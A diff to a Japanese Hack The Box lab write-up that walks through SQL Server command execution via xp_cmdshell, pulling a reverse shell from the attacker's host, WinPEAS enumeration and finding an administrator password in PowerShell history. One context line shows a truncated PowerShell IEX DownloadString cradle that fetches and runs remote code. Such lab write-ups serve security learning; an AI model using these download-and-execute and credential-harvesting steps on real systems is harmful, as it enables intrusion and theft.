@@ -6,6 +6,7 @@
 #mssqlclient.py を使って、SQL Serverにログインして任意コマンドを実行できるようにして、
 ReverseShellをAttackerからダウンロードしてシェルを使えるようにする問題。
 
+権限昇格を行うために #WinPEAS で情報収集したところ、
 HTBマシンのコマンド履歴に管理者権限のパスワードがあり、
 それを使って #psexec.py でアクセスする。
 
@@ -264,6 +265,8 @@ SQL> EXEC xp_cmdshell 'echo IEX(New-Object Net.WebClient).DownloadString("http:/
 実行結果のうち、赤文字になっている箇所が脆弱性があり、権限昇格できる情報とのこと。
 
 [WinPEASの実行ファイル](https://github.com/carlospolop/PEASS-ng/blob/master/winPEAS/winPEASexe/binaries/x64/Release/winPEASx64.exe)l
+
+[WinPEASの詳細説明](https://book.hacktricks.xyz/windows/windows-local-privilege-escalation)
 
 実行した結果```C:\Users\sql_svc\AppData\Roaming\Microsoft\Windows\PowerShell\PSReadLine\ConsoleHost_history.txt```が赤文字で表示される。
 
